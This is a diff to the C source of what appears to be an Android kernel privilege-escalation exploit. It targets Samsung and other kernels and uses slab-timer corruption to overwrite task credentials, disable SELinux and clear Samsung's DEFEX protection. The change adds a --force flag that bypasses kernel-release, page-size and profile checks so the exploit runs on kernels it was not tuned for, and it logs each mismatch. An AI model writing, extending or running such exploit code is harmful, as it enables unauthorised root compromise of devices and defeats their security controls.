@@ -103,6 +103,13 @@
  */
 #define TIMER_SAMSUNG_MARKER "TIMER_SAMSUNG=1"
 /*
+ * Feature marker for --force.  Same idea as the Samsung marker: an app that
+ * offers the switch scans for this literal and only passes the flag to a
+ * binary that carries it, so an older binary is never handed an argument it
+ * would have to parse as a mode name.
+ */
+#define TIMER_FORCE_MARKER "TIMER_FORCE=1"
+/*
  * Samsung mode is pinned to the diabl0w/KernelSU build.  It shares the
  * upstream KernelSU package name (its release is identified by a
  * samsung-v* manager versionName), so a profile that points at any other
@@ -450,6 +457,14 @@ static int release_prefix_matches(const char *prefix, const char *running)
     return running[lp] == '\0' || running[lp] == '-';
 }
 
+/*
+ * --force is set from argv but read by load_conf(), which runs before main's
+ * argument loop reaches the flag, so the state has to be declared above it.
+ * logf() is likewise forward-declared here for the same reason.
+ */
+static int g_force;
+static void logf(const char *fmt, ...);
+
 static int load_conf(const char *path)
 {
     FILE *f;
@@ -469,6 +484,12 @@ static int load_conf(const char *path)
 
     if (g_conf_overflow)
         return -1;
+    /*
+     * Required fields are never relaxed, with or without --force.  A zeroed
+     * offset does not produce a failed plant, it writes the endgame over
+     * whatever happens to sit at that address, so a conf missing one is a
+     * broken conf rather than a mismatched one.
+     */
     if (!g_cfg.static_timer_site || !g_cfg.selinux_state_static ||
         !g_cfg.task_cred_off || !g_cfg.copy_process_low21 ||
         !g_cfg.task_alloc_bytes || !g_cfg.ksu_kmi[0] || !g_cfg.cred_req ||
@@ -487,40 +508,78 @@ static int load_conf(const char *path)
         g_cfg.cred_size = g_cfg.cred_req;
     g_cfg.timer_site_low21 = g_cfg.static_timer_site & 0x1fffffULL;
 
+    /*
+     * Identity mismatches below are what --force relaxes: they say "this
+     * profile belongs to another kernel", which is exactly the case it exists
+     * for.  Each one is logged with both values so the resulting run can be
+     * read as "ran anyway, here is how far off it was".
+     */
     if (g_cfg.release[0] && !release_matches(g_cfg.release, g_kernel))
     {
-        fprintf(stderr, "[-] conf release mismatch: conf=%s running=%s\n",
-                g_cfg.release, g_kernel);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr, "[-] conf release mismatch: conf=%s running=%s\n",
+                    g_cfg.release, g_kernel);
+            return -1;
+        }
+        logf("[force] conf release mismatch: conf=%s running=%s"
+             " - running anyway\n", g_cfg.release, g_kernel);
     }
     if (g_cfg.release_prefix[0] &&
         !release_prefix_matches(g_cfg.release_prefix, g_kernel))
     {
-        fprintf(stderr, "[-] conf release prefix mismatch: conf=%s running=%s\n",
-                g_cfg.release_prefix, g_kernel);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr, "[-] conf release prefix mismatch: conf=%s"
+                    " running=%s\n", g_cfg.release_prefix, g_kernel);
+            return -1;
+        }
+        logf("[force] conf release prefix mismatch: conf=%s running=%s"
+             " - running anyway\n", g_cfg.release_prefix, g_kernel);
     }
     if (g_cfg.samsung_mode && !g_cfg.defex_creds_hash)
     {
-        fprintf(stderr,
-                "[-] samsung profile missing defex_creds_hash: %s\n", path);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] samsung profile missing defex_creds_hash: %s\n", path);
+            return -1;
+        }
+        logf("[force] samsung profile missing defex_creds_hash - the DEFEX"
+             " clear will write to offset 0 and is likely to fail\n");
     }
     if (g_cfg.samsung_mode &&
         strcmp(g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE) != 0)
     {
-        fprintf(stderr,
-                "[-] samsung profile targets %s; Samsung mode requires"
-                " the diabl0w/KernelSU build (%s)\n",
-                g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] samsung profile targets %s; Samsung mode requires"
+                    " the diabl0w/KernelSU build (%s)\n",
+                    g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
+            return -1;
+        }
+        logf("[force] samsung profile targets %s, not %s - running anyway\n",
+             g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
     }
     if (g_cfg.page_size != (unsigned long)sysconf(_SC_PAGESIZE))
     {
-        fprintf(stderr,
-                "[-] conf page size mismatch: conf=%lu running=%ld\n",
-                g_cfg.page_size, sysconf(_SC_PAGESIZE));
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] conf page size mismatch: conf=%lu running=%ld\n",
+                    g_cfg.page_size, sysconf(_SC_PAGESIZE));
+            return -1;
+        }
+        /*
+         * PAGE is a compile-time-shaped macro over g_tgt->page_size and feeds
+         * SLAB_MASK and every offset derived from it, so this one is not a
+         * cosmetic difference: the plant will look for a slab at a period the
+         * kernel does not use.  It is still the user's call under --force.
+         */
+        logf("[force] conf page size mismatch: conf=%lu running=%ld - every"
+             " slab offset is derived from it, expect the plant to miss\n",
+             g_cfg.page_size, sysconf(_SC_PAGESIZE));
     }
     if (!g_cfg.page_size || !g_cfg.slab_size ||
         (g_cfg.page_size & (g_cfg.page_size - 1)) ||
@@ -528,6 +587,34 @@ static int load_conf(const char *path)
     {
         fprintf(stderr, "[-] conf page/slab size is not a power of two\n");
         return -1;
+    }
+
+    /*
+     * Structural sanity that keeps a coherent plant possible at all.  These
+     * are fatal under --force too: a slab that is not page_size << slab_order
+     * or a timer_site that cannot be expressed in the 21 bits the filter
+     * compares cannot be "tried anyway" - the run would either never match
+     * its own anchor or write outside the object it just freed.
+     */
+    if (g_force)
+    {
+        if (g_cfg.slab_size != ((unsigned long)g_cfg.page_size <<
+                                g_cfg.slab_order))
+        {
+            fprintf(stderr, "[-] --force: slab_size %#lx != page_size %#lx <<"
+                    " slab_order %u; this profile cannot describe a slab,"
+                    " refusing\n", g_cfg.slab_size,
+                    (unsigned long)g_cfg.page_size, g_cfg.slab_order);
+            return -1;
+        }
+        if (g_cfg.timer_site_low21 !=
+            (g_cfg.static_timer_site & 0x1fffffULL))
+        {
+            fprintf(stderr, "[-] --force: timer_site %#llx is inconsistent"
+                    " with itself, refusing\n",
+                    (unsigned long long)g_cfg.static_timer_site);
+            return -1;
+        }
     }
 
     base = strrchr(path, '/');
@@ -3699,7 +3786,7 @@ static void detect_device(void)
 static void print_usage(const char *argv0)
 {
     fprintf(stderr,
-            "usage: %s --conf <conf> [--protocol N] [--samsung]"
+            "usage: %s --conf <conf> [--protocol N] [--samsung] [--force]"
             " [ids|leak|shell|fake|permissive] [target|selfcheck|probe|cpu N]\n",
             argv0 ? argv0 : "timer");
 }
@@ -3798,6 +3885,11 @@ int main(int argc, char **argv)
             g_samsung_stage = 1;
             argi++;
         }
+        else if (!strcmp(argv[argi], "--force"))
+        {
+            g_force = 1;
+            argi++;
+        }
         else
         {
             break;
@@ -3856,6 +3948,13 @@ int main(int argc, char **argv)
     }
     logf("[+] device=%s kernel=%s pagesize=%ld profile=%s conf=%s\n",
          g_device, g_kernel, sysconf(_SC_PAGESIZE), g_tgt->name, conf_path);
+    if (g_force)
+    {
+        logf("[!] FORCE MODE: profile gates are logged, not enforced.\n");
+        logf("[!] This profile was not derived for this kernel.  A run that"
+             " does not match will most likely hang the plant or fail at the"
+             " slab stage; stop here if you wanted a real result.\n");
+    }
     if (g_samsung_stage)
         logf("[+] samsung endgame enabled (package=%s defex=%#llx)\n",
              g_cfg.samsung_package, DEFEX_CREDS_HASH_STATIC);
@@ -3868,11 +3967,11 @@ int main(int argc, char **argv)
     {
         printf("target=lynx\ndevice=%s\nkernel=%s\npagesize=%lu\n"
                "profile=%s\nconf=%s\ntimer_site=%#llx\nprotocol=%d\n"
-               "samsung=%d\n%s\n%s\n",
+               "samsung=%d\n%s\n%s\n%s\n",
                g_device, g_kernel, (unsigned long)PAGE, g_tgt->name,
                conf_path, (unsigned long long)STATIC_TIMER_SITE,
                APP_PROTOCOL, g_cfg.samsung_mode, TIMER_PROTOCOL_MARKER,
-               TIMER_SAMSUNG_MARKER);
+               TIMER_SAMSUNG_MARKER, TIMER_FORCE_MARKER);
         return 0;
     }
 
